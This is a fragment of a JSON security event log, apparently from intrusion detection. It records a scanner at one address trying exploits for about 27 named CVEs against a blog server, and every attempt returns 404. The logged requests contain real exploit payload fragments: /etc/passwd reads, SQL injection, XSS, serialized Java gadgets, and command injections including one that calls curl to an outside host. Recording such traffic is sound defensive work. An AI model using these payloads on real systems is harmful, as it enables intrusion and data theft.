+   "number": 40,
+   "member": "",
+   "group": "",
+   "message": "POST /apply_sec.cgi at 10.10.20.12 in the body: cat /etc/passwd"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Oracle WebLogic Server - Remote Command Execution (CVE-2019-2725) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page (2 times)",
+   "number": 41,
+   "member": "",
+   "group": "",
+   "message": "POST /wls-wsat/CoordinatorPortType at 10.10.20.12 in the body: ery/><work:WorkContext xmlns:work=\"http://bea.com/2004/06/soap/workarea/\"><class><string>oracle.toplink.internal.sessions.UnitOfWorkChangeSet</string><void><arr"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness SonicWall SRA 4600 VPN - SQL Injection (CVE-2019-7481) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 42,
+   "member": "",
+   "group": "",
+   "message": "POST /cgi-bin/supportInstaller at 10.10.20.12 in the body: fromEmailInvite=1&customerTID=unpossible' UNION SELECT 0,0,0,11132*379123,0,0,0,0--"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Drupal - Remote Code Execution (CVE-2019-6340) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 43,
+   "member": "",
+   "group": "",
+   "message": "POST /node/1?_format=hal_json at 10.10.20.12 in the body: Psr7\\\\FnStream\\\":2:{s:33:\\\"\\u0000GuzzleHttp\\\\Psr7\\\\FnStream\\u0000methods\\\";a:1:{s:5:\\\"close\\\";a:2:{i:0;O:23:\\\"GuzzleHttp\\\\HandlerStack\\\":3:{s:32:\\\"\\u0000GuzzleH"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Zimbra Collaboration Suite - SSRF (CVE-2019-9621) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 44,
+   "member": "",
+   "group": "",
+   "message": "POST /autodiscover at 10.10.20.12 in the body: <!DOCTYPE soap ["
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Atlassian Confluence Server - Path Traversal (CVE-2019-3396) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 45,
+   "member": "",
+   "group": "",
+   "message": "POST /rest/tinymce/1/macro/preview at 10.10.20.12 in the body: :\"https://www.viddler.com/v/23464dc5\",\"width\":\"1000\",\"height\":\"1000\",\"_template\":\"../web.xml\"}}}"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Sonatype Nexus Repository Manager  <3.15.0 - Remote Code Execution (CVE-2019-7238) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 46,
+   "member": "",
+   "group": "",
+   "message": "POST /service/extdirect at 10.10.20.12 in the body: e\": \"function(x, y, z, c, integer, defineClass){   c=1.class.forName('java.lang.Character');   integer=1.class;   x='cafebabe0000003100ae0a001f00560a005700580a0"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Oracle WebLogic Server - Remote Command Execution (CVE-2017-10271) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page (2 times)",
+   "number": 47,
+   "member": "",
+   "group": "",
+   "message": "POST /wls-wsat/CoordinatorPortType at 10.10.20.12 in the body: tesTo><work:WorkContext xmlns:work=\"http://bea.com/2004/06/soap/workarea/\"><java><class><string>org.slf4j.ext.EventData</string><void><string><java><void class="
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness eMerge E3 1.00-06 - Remote Code Execution (CVE-2019-7256) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 48,
+   "member": "",
+   "group": "",
+   "message": "GET /card_scan.php?No=30&ReaderNo=%60cat%20/etc/passwd%20%3E%20upGnHeuddI.txt%60 at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Synacor Zimbra Collaboration <8.7.11p10 - XML External Entity Injection (CVE-2019-9670) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 49,
+   "member": "",
+   "group": "",
+   "message": "POST /Autodiscover/Autodiscover.xml at 10.10.20.12 in the body: <!DOCTYPE xxe ["
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Buffalo WSR-2533DHPL2 - Path Traversal (CVE-2021-20090) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 50,
+   "member": "",
+   "group": "",
+   "message": "POST /console/images/%252e%252e%252fconsole.portal at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Oracle Weblogic Server - Remote Command Execution (CVE-2020-14882) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 51,
+   "member": "",
+   "group": "",
+   "message": "POST /console/images/%252e%252e%252fconsole.portal at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Oracle Fusion Middleware WebLogic Server Administration Console - Remote Code Execution (CVE-2020-14883) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page (2 times)",
+   "number": 52,
+   "member": "",
+   "group": "",
+   "message": "POST /console/images/%252e%252e%252fconsole.portal at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Roundcube Webmail - Command Injection (CVE-2020-12641) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page (2 times)",
+   "number": 53,
+   "member": "",
+   "group": "",
+   "message": "POST /installer/index.php at 10.10.20.12 in the body: enigma&_plugins_zipdownload=zipdownload&submit=UPDATE+CONFIG&G&_im_convert_path=curl+http%3a//example.com"
+  },
+  {
+   "time": "2027-01-19 14:30:06",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness DrayTek Vigor - Command Injection (CVE-2020-15415) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 54,
+   "member": "",
+   "group": "",
+   "message": "POST /cgi-bin/mainfunction.cgi/cvmcfgupload?1=2 at 10.10.20.12 in the body: Content-Disposition: form-data; name=\"abc\"; filename=\"t';id;echo '1_\""
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Sonatype Nexus Repository Manager 3 - Remote Code Execution (CVE-2020-10199) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 55,
+   "member": "",
+   "group": "",
+   "message": "POST /service/rest/beta/repositories/bower/group at 10.10.20.12 in the body: fault\", \"strictContentTypeValidation\": \"true\"}, \"group\": {\"memberNames\": [\"$\\\\A{3*3333}\"]}}"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness WordPress File Manager Plugin - Remote Code Execution (CVE-2020-25213) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 56,
+   "member": "",
+   "group": "",
+   "message": "POST /wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness SaltStack <=3002 - Shell Injection (CVE-2020-16846) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 57,
+   "member": "",
+   "group": "",
+   "message": "POST /run at 10.10.20.12 in the body: token=1337&client=ssh&tgt=*&fun=a&roster=ksfali&ssh_priv=ixfjo"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness MobileIron Core & Connector <= v10.6 & Sentry <= v9.8 - Remote Code Execution (CVE-2020-15505) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 58,
+   "member": "",
+   "group": "",
+   "message": "POST /mifs/.;/services/LogService at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Fuel CMS 1.4.7 - SQL Injection (CVE-2020-17463) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 59,
+   "member": "",
+   "group": "",
+   "message": "GET /fuel/pages/items/?search_term&published&layout&limit=50&view_type=list&offset=0&order=asc&col=location+AND+(SELECT+1340+FROM+(SELECT(SLEEP(6)))ULQV)&fuel_inline=0 at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Cisco ASA/FTD Software - Cross-Site Scripting (CVE-2020-3580) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 60,
+   "member": "",
+   "group": "",
+   "message": "POST /+CSCOE+/saml/sp/acs?tgname=a at 10.10.20.12 in the body: SAMLResponse=\"><svg/onload=alert(/3O1GZ6qw4hkRVHO0m8dv7Fbstfq/)>"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness F5 BIG-IP TMUI - Remote Code Execution (CVE-2020-5902) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page (2 times)",
+   "number": 61,
+   "member": "",
+   "group": "",
+   "message": "GET /tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp?fileName=/etc/passwd at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness SAP NetWeaver AS JAVA 7.30-7.50 - Remote Admin Addition (CVE-2020-6287) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 62,
+   "member": "",
+   "group": "",
+   "message": "POST /CTCWebService/CTCWebServiceBean/ConfigServlet at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Apache Airflow <=1.10.10 - Remote Code Execution (CVE-2020-11978) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 63,
+   "member": "",
+   "group": "",
+   "message": "POST /api/experimental/dags/example_trigger_target_dag/dag_runs at 10.10.20.12 in the body: {\"conf\": {\"message\": \"\\\"; touch test #\"}}"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness DrayTek - Remote Code Execution (CVE-2020-8515) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 64,
+   "member": "",
+   "group": "",
+   "message": "POST /cgi-bin/mainfunction.cgi at 10.10.20.12 in the body: /bin/cat${IFS}/etc/passwd"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness SAP Solution Manager 7.2 - Remote Command Execution (CVE-2020-6207) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page",
+   "number": 65,
+   "member": "",
+   "group": "",
+   "message": "POST /EemAdminService/EemAdmin at 10.10.20.12"
+  },
+  {
+   "time": "2027-01-19 14:30:07",
+   "address": "198.51.100.78",
+   "account": "",
+   "text": "tried the weakness Liferay Portal Unauthenticated < 7.2.1 CE GA2 - Remote Code Execution (CVE-2020-7961) at port 80 of BLOG01 (10.10.20.12); the server answered 404: there is no such page (2 times)",
+   "number": 66,
+   "member": "",
+   "group": "",
+   "message": "POST /api/jsonws/invoke at 10.10.20.12 in the body: onnectionPoolDataSource={\"userOverridesAsString\":\"HexAsciiSerializedMap:ACED0005737200116A6176612E7574696C2E48617368536574BA44859596B8B7340300007870770C00000002"
+  }
+ ],
+ "decided_after": 0.0
+}
